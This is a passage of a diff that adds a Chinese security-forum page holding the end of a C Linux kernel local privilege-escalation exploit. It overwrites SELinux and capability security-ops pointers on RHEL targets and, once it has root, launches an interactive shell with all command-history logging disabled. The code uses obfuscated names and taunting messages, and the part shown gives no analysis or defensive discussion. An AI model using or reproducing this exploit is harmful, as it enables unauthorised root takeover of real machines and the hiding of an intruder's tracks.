+&nbsp; &nbsp; magiclen = get_socklen(_m_fops, Y0Y0STOP); <br>
+&nbsp; &nbsp; magiclen -= 7*sizeof(__yyrhdgdtfs66ytgetrfd); <br>
+&nbsp; &nbsp; __gggdfstsgdt_dddex("$$$ m4q1c p0rt4l l3n f0und: 0x%x\n", magiclen);&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ 0v3r thr0w f0ps g0v3rnm3nt\n"); <br>
+&nbsp; &nbsp; bitch_call(&amp;at, (void*)Y0Y0STOP); <br>
+&nbsp; &nbsp; sleep(1); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; fd = open(TMAGIC_66TDFDRTS, O_RDONLY); <br>
+&nbsp; &nbsp; if(fd &lt; 0) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;__xxxfdgftr_hshsgdt("!!! fuq t1m3r_l1st"); <br>
+&nbsp; &nbsp;&nbsp; &nbsp; <br>
+&nbsp; &nbsp; pfd.fd = fd; <br>
+&nbsp; &nbsp; pfd.events = POLLIN | POLLOUT; <br>
+&nbsp; &nbsp; poll(&amp;pfd, 1, 0); <br>
+&nbsp;&nbsp;} <br>
+&nbsp;&nbsp;else if(uselsm) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; int msqid; <br>
+&nbsp; &nbsp; __yyrhdgdtfs66ytgetrfd selinux_msg_off = curr_target-&gt;selinux_ops + (8*RHEL_LSM_OFF); <br>
+&nbsp; &nbsp; __yyrhdgdtfs66ytgetrfd dummy_msg_off&nbsp; &nbsp;= curr_target-&gt;dummy_security_ops + (8*RHEL_LSM_OFF); <br>
+&nbsp; &nbsp; __yyrhdgdtfs66ytgetrfd capability_msg_off = curr_target-&gt;capability_ops + (8*RHEL_LSM_OFF); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; msqid = msgget(0, IPC_PRIVATE|0600); <br>
+&nbsp; &nbsp; if(msqid &lt; 0) <br>
+&nbsp; &nbsp;&nbsp; &nbsp;__xxxfdgftr_hshsgdt("!!! fuqqqqqq msgg3t"); <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; magiclen =&nbsp;&nbsp;get_socklen(selinux_msg_off, Y0Y0STOP); <br>
+&nbsp; &nbsp; __setmcbuffer(J0J0S); <br>
+&nbsp; &nbsp; bitch_call(&amp;at, (void*)Y0Y0STOP); <br>
+&nbsp; &nbsp; magiclen = get_socklen(selinux_msg_off+4, Y0Y0STOP); <br>
+&nbsp; &nbsp; __setmcbuffer(0); <br>
+&nbsp; &nbsp; bitch_call(&amp;at, (void*)Y0Y0STOP); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; magiclen =&nbsp;&nbsp;get_socklen(dummy_msg_off, Y0Y0STOP); <br>
+&nbsp; &nbsp; __setmcbuffer(J0J0S); <br>
+&nbsp; &nbsp; bitch_call(&amp;at, (void*)Y0Y0STOP); <br>
+&nbsp; &nbsp; magiclen =&nbsp;&nbsp;get_socklen(dummy_msg_off+4, Y0Y0STOP); <br>
+&nbsp; &nbsp; __setmcbuffer(0); <br>
+&nbsp; &nbsp; bitch_call(&amp;at, (void*)Y0Y0STOP); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; magiclen =&nbsp;&nbsp;get_socklen(capability_msg_off, Y0Y0STOP); <br>
+&nbsp; &nbsp; __setmcbuffer(J0J0S); <br>
+&nbsp; &nbsp; bitch_call(&amp;at, (void*)Y0Y0STOP); <br>
+&nbsp; &nbsp; magiclen =&nbsp;&nbsp;get_socklen(capability_msg_off+4, Y0Y0STOP); <br>
+&nbsp; &nbsp; __setmcbuffer(0); <br>
+&nbsp; &nbsp; bitch_call(&amp;at, (void*)Y0Y0STOP); <br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp;<br>
+&nbsp; &nbsp; msgctl(msqid, IPC_RMID, (struct msqid_ds *) NULL); // exploit it <br>
+&nbsp;&nbsp;} <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;munmap((void*)Y0Y0CMAP, PAGE_SIZE); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;/* exec */<br>
+&nbsp;&nbsp;if(getuid() == 0) <br>
+&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp; pid_t pid; <br>
+&nbsp; &nbsp; __pppp_tegddewyfg("$$$ bl1ng bl1ng n1gg4 :PppPpPPpPPPpP\n"); <br>
+&nbsp; &nbsp; pid = fork(); <br>
+&nbsp; &nbsp; if(pid == 0) <br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;char *args[] = {"/bin/sh", "-i", NULL}; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;char *envp[] = {"TERM=linux", "BASH_HISTORY=/dev/null", "HISTORY=/dev/null", "history=/dev/null", "HISTFILE=/dev/null", "HISTFILESIZE=0", <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "PATH=/bin:/sbin:/usr/sbin:/usr/bin:/usr/local/bin:/usr/local/sbin", NULL }; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;execve("/bin/sh", args, envp); <br>
+&nbsp; &nbsp; }&nbsp; &nbsp;<br>
+&nbsp; &nbsp; else&nbsp; &nbsp;<br>
+&nbsp; &nbsp; { <br>
+&nbsp; &nbsp;&nbsp; &nbsp;int status; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;waitpid(pid, &amp;status, 0); <br>
+&nbsp; &nbsp; } <br>
+&nbsp;&nbsp;} <br>
+&nbsp;&nbsp;else<br>
+&nbsp; &nbsp; __pppp_tegddewyfg("!!! y0u fuq1ng f41l. g3t th3 fuq 0ut!\n"); <br>
+&nbsp; &nbsp;<br>
+&nbsp;&nbsp;close(s); <br>
+&nbsp;&nbsp;return 0; <br>
+} <br>
+<br>
+#endif // -m32</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Wireless-articles.html">手机无线</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/67_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5967.html"><span>xiaoxiaoabc</span></a><span class="posts">68篇文章</span><span class="posts">777篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
